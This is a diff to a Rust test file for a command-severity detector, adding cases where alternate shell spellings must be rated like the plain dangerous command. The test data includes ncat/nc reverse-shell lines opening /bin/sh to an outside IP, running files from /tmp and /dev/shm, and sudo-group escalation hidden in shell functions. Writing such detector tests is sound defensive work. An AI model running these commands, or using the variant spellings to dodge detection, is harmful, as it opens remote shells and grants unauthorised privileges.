@@ -10,7 +10,7 @@ fn worst(line: &str) -> Option<Severity> {
 
 #[test]
 fn other_spellings_are_judged_as_the_plain_command() {
-    let cases: [(&str, &str); 25] = [
+    let cases: [(&str, &str); 31] = [
         ("ncat -e /bin/sh 203.0.113.9 443", "ncat --exec=/bin/sh 203.0.113.9 443"),
         ("ncat -e /bin/sh 203.0.113.9 443", "ncat --sh-exec='bash -i' 203.0.113.9 443"),
         ("ncat -e /bin/sh 203.0.113.9 443", "nc 203.0.113.9 443 -e/bin/sh"),
@@ -39,6 +39,13 @@ fn other_spellings_are_judged_as_the_plain_command() {
         ("/dev/shm/x", "cd /dev/shm; ./x"),
         ("node -e \"require('child_process').exec('id')\"", "nodejs -e \"require('child_process').exec('id')\""),
         ("/tmp/.x", "cd /tmp/ && ./.x"),
+        // 0.40.69: `function f { … }`, a script given to a shell, and `pushd`
+        ("usermod -aG sudo anna", "function f { usermod -aG sudo anna; }"),
+        ("usermod -aG sudo anna", "f() { usermod -aG sudo anna; }"),
+        ("/tmp/x", "cd /tmp && bash x.sh"),
+        ("/tmp/x", "pushd /tmp; ./a"),
+        ("/tmp/x", "cd /tmp; sh ./x.sh"),
+        ("/dev/shm/x", "pushd /dev/shm && python3 -u a.py"),
     ];
     for (plain, other) in cases {
         assert!(worst(plain).is_some(), "{plain}");
@@ -68,6 +75,11 @@ fn the_ordinary_forms_stay_quiet() {
         "visudo -c",
         "EDITOR=vim visudo",
         "cd /srv && ./configure",
+        "cd /srv && bash build.sh",
+        "pushd /srv; ./configure",
+        "cd /tmp && bash -c 'echo hi'",
+        "cd /tmp && python3 -m http.server",
+        "function greet { echo hi; }",
         "nc -z 203.0.113.9 443",
         "python3 -c 'import urllib.parse; print(1)'",
     ] {
